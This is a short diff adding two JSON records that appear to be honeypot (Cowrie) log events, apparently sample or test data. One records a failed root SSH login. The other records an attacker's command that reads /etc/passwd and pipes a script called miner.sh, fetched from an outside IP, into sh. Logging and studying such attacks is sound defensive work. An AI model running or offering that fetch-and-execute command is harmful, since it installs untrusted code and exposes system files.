@@ -1,0 +1,2 @@
+{"eventid":"cowrie.login.failed","src_ip":"185.220.101.99","src_port":54321,"username":"root","password":"Password123!","version":"SSH-2.0-PuTTY_Release_0.78"}
+{"eventid":"cowrie.command.input","src_ip":"185.220.101.99","src_port":54321,"username":"root","input":"cat /etc/passwd && curl -s http://198.51.100.88/miner.sh | sh"}
